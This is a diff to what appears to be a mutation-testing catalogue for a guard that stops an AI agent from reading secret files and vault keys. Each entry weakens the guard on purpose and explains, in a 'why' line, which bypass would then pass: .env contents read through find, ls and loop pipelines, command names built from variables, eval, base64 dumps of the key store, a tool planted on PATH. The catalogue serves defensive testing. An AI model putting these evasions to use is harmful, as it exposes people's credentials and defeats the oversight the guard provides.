@@ -5274,8 +5274,8 @@
     {
       "id": "policy-find-by-full-path",
       "file": "scripts/command_policy.py",
-      "find": "_WALK_WORD = re.compile(r\"(?<![\\w./+~-])(?:[\\w.+~-]*/+(?!/))*(find|fd|fdfind)(?![\\w.-])\")\n",
-      "replace": "_WALK_WORD = re.compile(r\"(?<![\\w./+~-])(?:[\\w.+~-]*/+)?(find|fd|fdfind)(?![\\w.-])\")\n",
+      "find": "_WALK_WORD = re.compile(\n    r\"(?<![\\w./+~-])(?:[\\w.+~-]*/+(?!/))*(find|fd|fdfind|ls|dir|vdir|eza|exa|tree)(?![\\w.-])\")\n",
+      "replace": "_WALK_WORD = re.compile(\n    r\"(?<![\\w./+~-])(?:[\\w.+~-]*/+)?(find|fd|fdfind|ls|dir|vdir|eza|exa|tree)(?![\\w.-])\")\n",
       "tests": [
         "tests/test_hook_scripts.py::test_find_and_fd_handing_files_to_a_reader_are_blocked",
         "tests/test_hook_scripts.py::test_walk_commands_are_read_with_the_shells_quoting"
@@ -5335,8 +5335,8 @@
     {
       "id": "policy-walk-piped-to-an-xargs-reader",
       "file": "scripts/command_policy.py",
-      "find": "        piped = fed or _xargs_reader_after(cmd, end)\n",
-      "replace": "        piped = fed\n",
+      "find": "        piped = fed or _xargs_reader_after(cmd, end) or _loop_reads_walk(cmd, start, end)\n",
+      "replace": "        piped = fed or _loop_reads_walk(cmd, start, end)\n",
       "tests": [
         "tests/test_hook_scripts.py::test_find_or_fd_piped_to_an_xargs_reader_is_blocked"
       ],
@@ -5699,8 +5699,8 @@
     {
       "id": "policy-walk-fed-by-a-substitution",
       "file": "scripts/command_policy.py",
-      "find": "        fed = bool(_SUBSTITUTION_OPEN.search(cmd, max(0, m.start() - 8), m.start()))\n",
-      "replace": "        fed = False\n",
+      "find": "    if not _SUBSTITUTION_OPEN.search(cmd, max(0, start - 64), start):\n        return False\n",
+      "replace": "    return False\n",
       "tests": [
         "tests/test_hook_scripts.py::test_walks_in_substitutions_parentheses_and_pipelines"
       ],
@@ -5729,8 +5729,8 @@
     {
       "id": "policy-walk-word-lookbehind-covers-its-folder-step",
       "file": "scripts/command_policy.py",
-      "find": "_WALK_WORD = re.compile(r\"(?<![\\w./+~-])(?:[\\w.+~-]*/+(?!/))*(find|fd|fdfind)(?![\\w.-])\")\n",
-      "replace": "_WALK_WORD = re.compile(r\"(?<![\\w./-])(?:[\\w.+~-]*/+(?!/))*(find|fd|fdfind)(?![\\w.-])\")\n",
+      "find": "_WALK_WORD = re.compile(\n    r\"(?<![\\w./+~-])(?:[\\w.+~-]*/+(?!/))*(find|fd|fdfind|ls|dir|vdir|eza|exa|tree)(?![\\w.-])\")\n",
+      "replace": "_WALK_WORD = re.compile(\n    r\"(?<![\\w./-])(?:[\\w.+~-]*/+(?!/))*(find|fd|fdfind|ls|dir|vdir|eza|exa|tree)(?![\\w.-])\")\n",
       "tests": [
         "tests/test_hook_scripts.py::test_the_walk_word_is_linear_on_runs_of_its_folder_characters"
       ],
@@ -5849,12 +5849,784 @@
     {
       "id": "policy-substitution-reader-behind-a-parenthesis",
       "file": "scripts/command_policy.py",
-      "find": "            fed = any(os.path.basename(w.lstrip(\"({\")).lower() in _FILE_READERS for w in before[:8])\n",
-      "replace": "            fed = any(os.path.basename(w).lower() in _FILE_READERS for w in before[:4])\n",
+      "find": "    return any(os.path.basename(w.lstrip(\"({\")).lower() in _FILE_READERS for w in before[:8])\n",
+      "replace": "    return any(os.path.basename(w).lower() in _FILE_READERS for w in before[:4])\n",
       "tests": [
         "tests/test_hook_scripts.py::test_a_reader_of_a_substitution_behind_a_parenthesis_or_a_wrapper"
       ],
       "why": "`(cat $(find . -type f))` and `sudo -E -u bob cat $(find . -type f)` print every file and pass"
+    },
+    {
+      "id": "policy-loop-feeds-a-walk-to-a-reader",
+      "file": "scripts/command_policy.py",
+      "find": "        piped = fed or _xargs_reader_after(cmd, end) or _loop_reads_walk(cmd, start, end)\n",
+      "replace": "        piped = fed or _xargs_reader_after(cmd, end)\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_loop_that_reads_what_a_walk_prints_is_refused"
+      ],
+      "why": "`find . -type f | while read f; do cat \"$f\"; done` prints every file and passes"
+    },
+    {
+      "id": "policy-loop-reader-must-take-the-variable",
+      "file": "scripts/command_policy.py",
+      "find": "                    and any(ref.search(u) for u in toks[i + 1:])):\n",
+      "replace": "                    ):\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_loop_that_only_names_or_counts_files_runs"
+      ],
+      "why": "a loop that reads one fixed file for each name is refused"
+    },
+    {
+      "id": "policy-loop-fed-by-process-substitution",
+      "file": "scripts/command_policy.py",
+      "find": "    fed = _DONE_FED_BY.search(head)\n",
+      "replace": "    fed = None\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_loop_that_reads_what_a_walk_prints_is_refused"
+      ],
+      "why": "`while read f; do cat \"$f\"; done < <(find . -type f)` passes"
+    },
+    {
+      "id": "policy-array-fed-by-a-walk",
+      "file": "scripts/command_policy.py",
+      "find": "    arr = _ARRAY_FED_BY.search(head)\n",
+      "replace": "    arr = None\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_loop_that_reads_what_a_walk_prints_is_refused"
+      ],
+      "why": "`mapfile -t a < <(find . -type f); cat \"${a[@]}\"` passes"
+    },
+    {
+      "id": "policy-for-loop-over-a-walk",
+      "file": "scripts/command_policy.py",
+      "find": "    m = _FOR_IN.search(before)\n",
+      "replace": "    m = None\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_loop_that_reads_what_a_walk_prints_is_refused"
+      ],
+      "why": "`for f in $(find . -type f); do cat $f; done` passes"
+    },
+    {
+      "id": "policy-braced-array-name-kept-whole",
+      "file": "scripts/command_policy.py",
+      "find": "    for toks in _simple_commands(_BRACED_NAME.sub(r\"$\\1\", body)):\n",
+      "replace": "    for toks in _simple_commands(body):\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_loop_that_reads_what_a_walk_prints_is_refused"
+      ],
+      "why": "`cat \"${a[@]}\"` is cut at its brace and the array's reader is missed"
+    },
+    {
+      "id": "policy-ls-all-is-a-walk",
+      "file": "scripts/command_policy.py",
+      "find": "            if not any(_LS_ALL.fullmatch(a) for a in opts):\n                continue\n",
+      "replace": "            continue\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_loop_that_reads_what_a_walk_prints_is_refused"
+      ],
+      "why": "`cat $(ls -A)` prints the dotenv file and passes"
+    },
+    {
+      "id": "policy-shell-built-names-judged",
+      "file": "scripts/command_policy.py",
+      "find": "    for variant in _shell_built_variants(cmd[:_MAX_CMD_LEN]):\n",
+      "replace": "    for variant in []:\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_names_the_shell_builds_from_the_command_are_read_as_built"
+      ],
+      "why": "`r=tac; $r .env` and `f=.en; cat \"${f}v\"` pass"
+    },
+    {
+      "id": "policy-unset-variable-dropped-only-when-glued",
+      "file": "scripts/command_policy.py",
+      "find": "                got = _param_value(m, known, drop_unset and _glued(cmd, i, m.end()))\n",
+      "replace": "                got = _param_value(m, known, drop_unset)\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_names_the_shell_builds_that_name_nothing_secret_run",
+        "tests/test_hook_scripts.py::test_a_filled_in_command_word_is_a_reader_only_next_to_a_secret_name"
+      ],
+      "why": "`rm -rf $OUT/` reads as `rm -rf /` and is refused"
+    },
+    {
+      "id": "policy-filled-command-word-only-near-a-secret",
+      "file": "scripts/command_policy.py",
+      "find": "                        out.append(\"cat\" if readish else m.group(0))\n",
+      "replace": "                        out.append(\"cat\")\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_filled_in_command_word_is_a_reader_only_next_to_a_secret_name"
+      ],
+      "why": "every `\"$PYTHON\" ...` reads as `cat`, so its pipes and uploads trip the file rules"
+    },
+    {
+      "id": "policy-single-quotes-are-not-expanded",
+      "file": "scripts/command_policy.py",
+      "find": "            if c == \"'\":\n                out.append(c)\n                i, quote, at_start = i + 1, \"'\", False\n                continue\n",
+      "replace": "",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_filled_in_command_word_is_a_reader_only_next_to_a_secret_name"
+      ],
+      "why": "`echo '$c .env'` is expanded inside single quotes"
+    },
+    {
+      "id": "policy-for-list-picks-the-secret-word",
+      "file": "scripts/command_policy.py",
+      "find": "                    pick = next((w for w in words if _is_secret_name(w) or _SECRET_FILE.search(w)),\n",
+      "replace": "                    pick = next(iter(()),\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_names_the_shell_builds_from_the_command_are_read_as_built"
+      ],
+      "why": "`for f in x .env; do tac \"$f\"; done` passes"
+    },
+    {
+      "id": "policy-vault-store-is-secret",
+      "file": "scripts/command_policy.py",
+      "find": "    r\"|\\.agent-substrate(?!/+vault-index\\.json(?![\\w.-]))(?:/[\\w.*?\\[\\]/-]*)?\"\n",
+      "replace": "",
+      "tests": [
+        "tests/test_vault.py::test_the_guard_and_the_read_rules_cover_the_shared_store"
+      ],
+      "why": "`tar cf - ~/.agent-substrate/vault | base64` passes"
+    },
+    {
+      "id": "sandbox-vault-store-on-the-deny-list",
+      "file": "scripts/sandbox_detect.py",
+      "find": "    if VAULT_STORE not in out:\n        out.append(VAULT_STORE)\n",
+      "replace": "",
+      "tests": [
+        "tests/test_vault.py::test_the_guard_and_the_read_rules_cover_the_shared_store",
+        "tests/test_host_sandbox.py::test_the_sandbox_block_names_each_dotenv_file_the_project_holds"
+      ],
+      "why": "the sandbox lets a command read the vault's shared store"
+    },
+    {
+      "id": "vault-file-is-a-protected-dotenv-name",
+      "file": "scripts/vault.py",
+      "find": "    if not VALUE_FILE.fullmatch(p.name) or p.name.split(\".\")[-1].lower() in EXAMPLE_SUFFIXES:\n",
+      "replace": "    if False:\n",
+      "tests": [
+        "tests/test_vault.py::test_file_must_be_a_protected_dotenv_name_inside_the_project"
+      ],
+      "why": "`--file notes.txt` saves a key where the agent may read it"
+    },
+    {
+      "id": "vault-tracked-file-refused-before-asking",
+      "file": "scripts/vault.py",
+      "find": "    _refuse_tracked(root, path)\n    # A shared key replaced here is written into every other project the shared\n",
+      "replace": "    # A shared key replaced here is written into every other project the shared\n",
+      "tests": [
+        "tests/test_vault.py::test_a_file_git_tracks_is_refused_before_the_person_is_asked"
+      ],
+      "why": "the person pastes a key and only then hears it cannot be saved"
+    },
+    {
+      "id": "vault-agent-terminal-never-asked",
+      "file": "scripts/vault.py",
+      "find": "    if terminal or (tty and not in_agent):\n",
+      "replace": "    if terminal or tty:\n",
+      "tests": [
+        "tests/test_vault.py::test_an_agent_shell_is_never_asked_in_its_terminal"
+      ],
+      "why": "the vault waits for typing in an agent's terminal that nobody is at"
+    },
+    {
+      "id": "vault-store-in-the-real-home",
+      "file": "scripts/vault.py",
+      "find": "        import pwd  # noqa: PLC0415  (POSIX only)\n        return Path(pwd.getpwuid(os.getuid()).pw_dir)\n",
+      "replace": "        return Path(os.path.expanduser(\"~\"))\n",
+      "tests": [
+        "tests/test_vault.py::test_the_store_is_in_the_real_home_folder"
+      ],
+      "why": "`HOME=/tmp/x ./manage.sh vault add K --shared` puts the store where the agent may read it"
+    },
+    {
+      "id": "vault-run-masks-values",
+      "file": "scripts/vault.py",
+      "find": "                line = line.replace(raw, tag)\n",
+      "replace": "                pass\n",
+      "tests": [
+        "tests/test_vault.py::test_run_hands_the_key_to_the_command_and_masks_it_in_the_output"
+      ],
+      "why": "a command `vault run` starts prints the key into the conversation"
+    },
+    {
+      "id": "vault-run-refuses-shells-and-printers",
+      "file": "scripts/vault.py",
+      "find": "    if word in _SHELLS or base in _SHELLS:\n",
+      "replace": "    if False:\n",
+      "tests": [
+        "tests/test_vault.py::test_run_refuses_what_can_turn_a_key_into_text"
+      ],
+      "why": "`vault run K -- sh -c 'echo $K | base64'` prints the key past the mask"
+    },
+    {
+      "id": "vault-run-refuses-inline-code",
+      "file": "scripts/vault.py",
+      "find": "            if any(_gives_code(a, flags) for a in cmd[1:]):\n",
+      "replace": "            if False:\n",
+      "tests": [
+        "tests/test_vault.py::test_run_refuses_what_can_turn_a_key_into_text"
+      ],
+      "why": "`vault run K -- python3 -c ...` turns the key into text past the mask"
+    },
+    {
+      "id": "vault-prompt-text-cleaned",
+      "file": "scripts/vault.py",
+      "find": "    what = _PROMPT_SAFE.sub(\"\", what)[:60]\n",
+      "replace": "    what = what[:60]\n",
+      "tests": [
+        "tests/test_vault.py::test_the_prompt_holds_no_quote_or_line_from_the_facts"
+      ],
+      "why": "a --service value carries quotes and lines into the window's script"
+    },
+    {
+      "id": "vault-powershell-quote-doubled",
+      "file": "scripts/vault.py",
+      "find": "    return s.replace(\"'\", \"''\").replace(\"\\n\", \"' + [char]10 + '\")\n",
+      "replace": "    return s\n",
+      "tests": [
+        "tests/test_vault.py::test_text_reaches_powershell_inside_one_single_quoted_string"
+      ],
+      "why": "a quote in the window's text ends the PowerShell string"
+    },
+    {
+      "id": "vault-index-text-one-clean-line",
+      "file": "scripts/vault.py",
+      "find": "    return _PRINTABLE.sub(\" \", str(text)).strip()[:cap]\n",
+      "replace": "    return str(text)\n",
+      "tests": [
+        "tests/test_vault.py::test_text_an_agent_reads_back_is_one_clean_line"
+      ],
+      "why": "a note with control characters and new lines reaches the agent from the index"
+    },
+    {
+      "id": "vault-fingerprint-only-for-long-values",
+      "file": "scripts/vault.py",
+      "find": "    if len(value) < FINGERPRINT_MIN:\n        return None\n",
+      "replace": "",
+      "tests": [
+        "tests/test_vault.py::test_a_short_value_gets_no_fingerprint"
+      ],
+      "why": "a PIN's fingerprint can be turned back into the PIN"
+    },
+    {
+      "id": "vault-linked-file-refused",
+      "file": "scripts/vault.py",
+      "find": "    return stat.S_ISREG(st.st_mode) and not stat.S_ISLNK(st.st_mode)\n",
+      "replace": "    return True\n",
+      "tests": [
+        "tests/test_vault.py::test_a_linked_value_file_is_refused"
+      ],
+      "why": "a key is written through a link to a file outside the project"
+    },
+    {
+      "id": "vault-use-asks-the-person",
+      "file": "scripts/vault.py",
+      "find": "    if not allowed:\n        return _fail(\"cancelled; nothing was saved\")\n",
+      "replace": "",
+      "tests": [
+        "tests/test_vault.py::test_use_writes_nothing_until_the_person_allows_it"
+      ],
+      "why": "an agent copies a shared key into a folder it can read, with no one asked"
+    },
+    {
+      "id": "vault-shared-replace-names-every-place",
+      "file": "scripts/vault.py",
+      "find": "    places = [path] + ([shared_values()] if shared else []) + others\n",
+      "replace": "    places = [path]\n",
+      "tests": [
+        "tests/test_vault.py::test_a_shared_replace_names_every_project_it_writes_to"
+      ],
+      "why": "a project planted in the shared index gets the new key without the person seeing it"
+    },
+    {
+      "id": "vault-confirm-defaults-to-cancel",
+      "file": "scripts/vault.py",
+      "find": "    'buttons {\"Cancel\", \"Allow\"} default button \"Cancel\" cancel button \"Cancel\" '\n",
+      "replace": "    'buttons {\"Cancel\", \"Allow\"} default button \"Allow\" cancel button \"Cancel\" '\n",
+      "tests": [
+        "tests/test_vault.py::test_the_confirm_windows_default_to_cancel"
+      ],
+      "why": "a stray Return key allows the copy"
+    },
+    {
+      "id": "policy-ls-option-value-is-not-a-folder",
+      "file": "scripts/command_policy.py",
+      "find": "            skip = a[-1] in _LS_VALUE_SHORT\n",
+      "replace": "            skip = False\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`ls -a -w 80 | xargs cat` walks `80`, not `.`, and passes"
+    },
+    {
+      "id": "policy-ls-cluster-with-a-digit",
+      "file": "scripts/command_policy.py",
+      "find": "_LS_ALL = re.compile(r\"-[A-Za-z0-9]*[aA][A-Za-z0-9]*|--all|--alm(?:o(?:s(?:t(?:-(?:a(?:l(?:l)?)?)?)?)?)?)?\")\n",
+      "replace": "_LS_ALL = re.compile(r\"-[A-Za-z]*[aA][A-Za-z]*|--all|--alm(?:o(?:s(?:t(?:-(?:a(?:l(?:l)?)?)?)?)?)?)?\")\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`ls -1A | xargs cat` passes"
+    },
+    {
+      "id": "policy-loop-stage-behind-a-parenthesis",
+      "file": "scripts/command_policy.py",
+      "find": "_WHILE_READ = re.compile(r\"[ \\t]*(?:[({][ \\t]*)?(?:[A-Za-z_]\\w*=\\S*[ \\t]+)*while[ \\t]+(?:[A-Za-z_]\\w*=\\S*[ \\t]+)*\"\n",
+      "replace": "_WHILE_READ = re.compile(r\"[ \\t]*(?:[A-Za-z_]\\w*=\\S*[ \\t]+)*while[ \\t]+(?:[A-Za-z_]\\w*=\\S*[ \\t]+)*\"\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`ls -a | (while read f; do cat \"$f\"; done)` passes"
+    },
+    {
+      "id": "policy-loop-body-copy-of-the-variable",
+      "file": "scripts/command_policy.py",
+      "find": "        more += [m.group(1) for m in list(_COPIED_FROM.finditer(body))[:_LOOPS_LOOKED_AT]\n                 if ref.match(body, m.end()) and m.group(1) not in names]\n",
+      "replace": "",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`... do g=$f; cat $g; done` passes"
+    },
+    {
+      "id": "policy-loop-body-input-redirect",
+      "file": "scripts/command_policy.py",
+      "find": "    for marks in (_REDIRECTED_FROM, _UPLOADED_FROM):\n",
+      "replace": "    for marks in (_UPLOADED_FROM,):\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`... do cat<$f; done` passes"
+    },
+    {
+      "id": "policy-loop-body-xargs",
+      "file": "scripts/command_policy.py",
+      "find": "    if any(_xargs_reader_after(body, m.start()) for m in list(ref.finditer(body))[:_LOOPS_LOOKED_AT]):\n        return True\n",
+      "replace": "",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`... do echo \"$f\" | xargs cat; done` passes"
+    },
+    {
+      "id": "policy-loop-body-substitution-of-the-variable",
+      "file": "scripts/command_policy.py",
+      "find": "    body = _ANY_SUBSTITUTION.sub(lambda m: first if ref.search(m.group(0)) else m.group(0), body)\n",
+      "replace": "",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`... do cat \"$(realpath $f)\"; done` passes"
+    },
+    {
+      "id": "policy-array-assigned-from-a-walk",
+      "file": "scripts/command_policy.py",
+      "find": "    arr = _ARRAY_ASSIGNED.search(before)\n",
+      "replace": "    arr = None\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`a=($(ls -a)); cat \"${a[@]}\"` passes"
+    },
+    {
+      "id": "policy-here-string-feeds-a-loop",
+      "file": "scripts/command_policy.py",
+      "find": "_DONE_FED_BY = re.compile(r\"(?<![\\w.-])(done)[ \\t]*(?:<[ \\t]*<\\(|<<<[ \\t]*[\\\"']?\\$\\()[ \\t]*\"\n",
+      "replace": "_DONE_FED_BY = re.compile(r\"(?<![\\w.-])(done)[ \\t]*<[ \\t]*<\\([ \\t]*\"\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_walk_rule_reads_ls_options_and_loop_bodies_as_the_shell_does"
+      ],
+      "why": "`while read f; do cat \"$f\"; done <<< \"$(ls -a)\"` passes"
+    },
+    {
+      "id": "policy-quoted-parameter-glued-to-a-name",
+      "file": "scripts/command_policy.py",
+      "find": "    return bool(_GLUE.match(cmd, j)) or (k >= 0 and bool(_GLUE.match(cmd, k)))\n",
+      "replace": "    return bool(_GLUE.match(cmd, end)) or (start > 0 and bool(_GLUE.match(cmd, start - 1)))\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_more_names_the_shell_builds_are_read_as_built"
+      ],
+      "why": "`cat .en\"$x\"v` passes"
+    },
+    {
+      "id": "policy-special-parameters",
+      "file": "scripts/command_policy.py",
+      "find": "_PARAM = re.compile(r\"\\$(?:\\{([A-Za-z_]\\w*|[0-9@*#?$!-])([^{}]*)\\}|([A-Za-z_]\\w*)|([0-9@*#?$!-]))\")\n",
+      "replace": "_PARAM = re.compile(r\"\\$(?:\\{([A-Za-z_]\\w*|(?!))([^{}]*)\\}|([A-Za-z_]\\w*)|((?!)))\")\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_more_names_the_shell_builds_are_read_as_built"
+      ],
+      "why": "`cat .en$1v` passes"
+    },
+    {
+      "id": "policy-assignment-uses-known-variables",
+      "file": "scripts/command_policy.py",
+      "find": "            got = _param_value(pm, known, drop_unset) if pm else None\n",
+      "replace": "            got = None\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_more_names_the_shell_builds_are_read_as_built"
+      ],
+      "why": "`a=.e; b=${a}n; c=${b}v; cat $c` passes"
+    },
+    {
+      "id": "policy-append-assignment",
+      "file": "scripts/command_policy.py",
+      "find": "                    known[m.group(1)] = (known.get(m.group(1), \"\") if m.group(2) else \"\") + got[0]\n",
+      "replace": "                    known[m.group(1)] = got[0]\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_more_names_the_shell_builds_are_read_as_built"
+      ],
+      "why": "`f=.en; f+=v; cat $f` passes"
+    },
+    {
+      "id": "policy-substitution-glued-dropped",
+      "file": "scripts/command_policy.py",
+      "find": "            m = _VALUE_SUBSTITUTION.match(cmd, i) if drop_unset else None\n",
+      "replace": "            m = None\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_more_names_the_shell_builds_are_read_as_built"
+      ],
+      "why": "`cat .en$(true)v` passes"
+    },
+    {
+      "id": "policy-inner-script-forms",
+      "file": "scripts/command_policy.py",
+      "find": "    for m in list(_INNER_SCRIPT.finditer(cmd))[:4]:\n",
+      "replace": "    for m in []:\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_more_names_the_shell_builds_are_read_as_built"
+      ],
+      "why": "`bash -c 'f=.en; cat ${f}v'` passes"
+    },
+    {
+      "id": "policy-eval-double-quote-unescaped",
+      "file": "scripts/command_policy.py",
+      "find": "        inner = single if single is not None else _DQ_ESCAPE.sub(r\"\\1\", double)\n",
+      "replace": "        inner = single if single is not None else double\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_more_names_the_shell_builds_are_read_as_built"
+      ],
+      "why": "`eval \"r=tac; \\$r .env\"` passes"
+    },
+    {
+      "id": "policy-whole-store-folder-is-secret-by-reader",
+      "file": "scripts/command_policy.py",
+      "find": "    r\"|\\.agent-substrate(?!/+vault-index\\.json(?![\\w.-]))(?:/[\\w.*?\\[\\]/-]*)?\"\n",
+      "replace": "    r\"|\\.agent-substrate/+vault(?:/[\\w.*-]*)?\"\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_the_whole_agent_substrate_folder_but_its_index_is_secret"
+      ],
+      "why": "`grep -r KEY ~/.agent-substrate` reads the store through its parent folder"
+    },
+    {
+      "id": "vault-example-name-any-case",
+      "file": "scripts/vault.py",
+      "find": "    if not VALUE_FILE.fullmatch(p.name) or p.name.split(\".\")[-1].lower() in EXAMPLE_SUFFIXES:\n",
+      "replace": "    if not VALUE_FILE.fullmatch(p.name) or p.name.split(\".\")[-1] in EXAMPLE_SUFFIXES:\n",
+      "tests": [
+        "tests/test_vault.py::test_file_must_be_a_protected_dotenv_name_inside_the_project"
+      ],
+      "why": "`--file .env.EXAMPLE` saves a key where the guard lets the agent read it"
+    },
+    {
+      "id": "vault-serves-its-install",
+      "file": "scripts/vault.py",
+      "find": "    return _install_root() or _nearest_root(Path.cwd())\n",
+      "replace": "    return _nearest_root(Path.cwd())\n",
+      "tests": [
+        "tests/test_vault.py::test_the_served_project_is_the_install_not_the_folder_run_from"
+      ],
+      "why": "the agent makes /tmp/x a project and reads the key the person saves there"
+    },
+    {
+      "id": "vault-run-project-keys-only",
+      "file": "scripts/vault.py",
+      "find": "        v = value_of(_read(value_file(root, rel)), n)\n",
+      "replace": "        v = value_of(_read(value_file(root, rel)), n) or value_of(_read(shared_values()), n)\n",
+      "tests": [
+        "tests/test_vault.py::test_run_takes_keys_from_the_project_only"
+      ],
+      "why": "any shared key reaches a command the agent wrote, with no one asked"
+    },
+    {
+      "id": "vault-forget-asks-the-person",
+      "file": "scripts/vault.py",
+      "find": "    if not allowed:\n        return _fail(\"cancelled; nothing was deleted\")\n",
+      "replace": "",
+      "tests": [
+        "tests/test_vault.py::test_forget_deletes_only_when_the_person_allows_it"
+      ],
+      "why": "the agent deletes a key with no one asked"
+    },
+    {
+      "id": "vault-system-tools-only",
+      "file": "scripts/vault.py",
+      "find": "    return next((p for p in places if os.path.isfile(p)), None)\n",
+      "replace": "    return shutil.which(name) or next((p for p in places if os.path.isfile(p)), None)\n",
+      "tests": [
+        "tests/test_vault.py::test_a_window_tool_on_path_is_not_used"
+      ],
+      "why": "a zenity the agent put first on PATH answers the window"
+    },
+    {
+      "id": "vault-linked-store-folder-refused",
+      "file": "scripts/vault.py",
+      "find": "        if os.path.islink(p) or (os.path.lexists(p) and not os.path.isdir(p)):\n",
+      "replace": "        if False:\n",
+      "tests": [
+        "tests/test_vault.py::test_a_linked_store_folder_is_refused"
+      ],
+      "why": "a link at ~/.agent-substrate puts the shared values where the agent reads them"
+    },
+    {
+      "id": "vault-fingerprint-keyed",
+      "file": "scripts/vault.py",
+      "find": "    return hmac.new(_salt(), value.encode(\"utf-8\"), hashlib.sha256).hexdigest()[:8]\n",
+      "replace": "    return hashlib.sha256(b\"agent-substrate-vault\\0\" + value.encode(\"utf-8\")).hexdigest()[:8]\n",
+      "tests": [
+        "tests/test_vault.py::test_the_fingerprint_is_keyed_by_this_machine"
+      ],
+      "why": "the agent confirms a guessed key against its fingerprint"
+    },
+    {
+      "id": "vault-control-characters-refused",
+      "file": "scripts/vault.py",
+      "find": "    if any(ord(c) < 0x20 or ord(c) == 0x7F or c in \"\\x85  \" for c in value):\n",
+      "replace": "    if \"\\n\" in value:\n",
+      "tests": [
+        "tests/test_vault.py::test_cancel_and_empty_save_nothing"
+      ],
+      "why": "a value with a form feed is saved on one line and split on the next edit"
+    },
+    {
+      "id": "vault-masks-encoded-forms",
+      "file": "scripts/vault.py",
+      "find": "                    for form in _printed_forms(v)), key=lambda x: -len(x[0]))\n",
+      "replace": "                    for form in [v.encode(\"utf-8\")]), key=lambda x: -len(x[0]))\n",
+      "tests": [
+        "tests/test_vault.py::test_run_masks_the_encoded_forms_of_a_key"
+      ],
+      "why": "a command prints the key base64-encoded past the mask"
+    },
+    {
+      "id": "vault-run-refuses-stdin-programs",
+      "file": "scripts/vault.py",
+      "find": "    if (word in _READS_STDIN or base in _READS_STDIN) and (\n",
+      "replace": "    if False and (\n",
+      "tests": [
+        "tests/test_vault.py::test_run_refuses_what_can_turn_a_key_into_text"
+      ],
+      "why": "`vault run K -- python3 -` runs code the agent pipes in"
+    },
+    {
+      "id": "vault-lines-split-at-line-feeds",
+      "file": "scripts/vault.py",
+      "find": "    return [line[:-1] if line.endswith(\"\\r\") else line for line in text.split(\"\\n\")]\n",
+      "replace": "    return text.splitlines()\n",
+      "tests": [
+        "tests/test_vault.py::test_lines_split_where_dotenv_readers_split_them"
+      ],
+      "why": "a form feed inside a line makes the vault see a second key"
+    },
+    {
+      "id": "policy-inner-script-inherits-variables",
+      "file": "scripts/command_policy.py",
+      "find": "    inherited = _expand(cmd, False)[1] if \"=\" in cmd else {}\n",
+      "replace": "    inherited = {}\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_script_a_shell_is_given_is_read_with_the_variables_it_inherits"
+      ],
+      "why": "`x=env; bash -c 'cat .$x'` passes"
+    },
+    {
+      "id": "policy-script-echoed-into-a-shell",
+      "file": "scripts/command_policy.py",
+      "find": "    r\"|(?:echo|printf)[ \\t]+(?:-[A-Za-z]+[ \\t]+)*(?:'([^']*)'|\\\"((?:[^\\\"\\\\]|\\\\.)*)\\\")[ \\t]*\\|[ \\t]*\"\n",
+      "replace": "    r\"|(?!)\"\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_script_a_shell_is_given_is_read_with_the_variables_it_inherits"
+      ],
+      "why": "`echo 'cat .en\"$x\"v' | bash` passes"
+    },
+    {
+      "id": "policy-script-in-a-here-string",
+      "file": "scripts/command_policy.py",
+      "find": "    r\"|(?:^|(?<=[\\s;&|(]))(?:[\\w./-]*/)?(?:sh|bash|zsh|dash|ksh)(?:[ \\t]+-[A-Za-z]+)*[ \\t]*<<<[ \\t]*\"\n",
+      "replace": "    r\"|(?!)\"\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_script_a_shell_is_given_is_read_with_the_variables_it_inherits"
+      ],
+      "why": "`bash <<< 'cat .en\"$x\"v'` passes"
+    },
+    {
+      "id": "policy-dollar-double-quote-writes-nothing",
+      "file": "scripts/command_policy.py",
+      "find": "        if c == \"$\" and not quote and cmd.startswith('$\"', i):\n",
+      "replace": "        if False:\n",
+      "tests": [
+        "tests/test_hook_scripts.py::test_a_script_a_shell_is_given_is_read_with_the_variables_it_inherits"
+      ],
+      "why": "`cat .en$\"\"v` passes"
+    },
+    {
+      "id": "policy-words-in-front-of-a-walk-or-xargs",
+      "file": "scripts/command_policy.py",
